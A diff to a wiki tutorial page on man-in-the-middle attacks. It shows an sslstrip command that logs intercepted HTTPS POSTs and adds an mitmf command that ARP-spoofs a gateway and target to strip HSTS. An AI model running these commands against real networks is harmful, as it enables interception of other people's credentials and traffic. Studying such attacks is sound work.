@@ -24,7 +24,17 @@ https://github.com/jennydaman/twlinux/wiki/Man-in-the-Middle-(MitM)-Attack-%E2%8
 sslstrip -w sslstrip.log -l 10000
 ```
 
- POSTs over SSL/TLS will be written to `sslstrip.log`.
+POSTs over SSL/TLS will be written to `sslstrip.log`.
+
+# MitM Framework
+
+We're on the forefront of the cyber-security arms-race.
+
+sslstrip+ (sslstrip2) attempts to overcome HSTS. It is ineffective against updated browsers and systems.
+
+```bash
+mitmf -i eth0 --gateway 192.168.0.1 --arp --spoof --target 192.168.0.4 -k –-hsts
+```
 
 *****
 
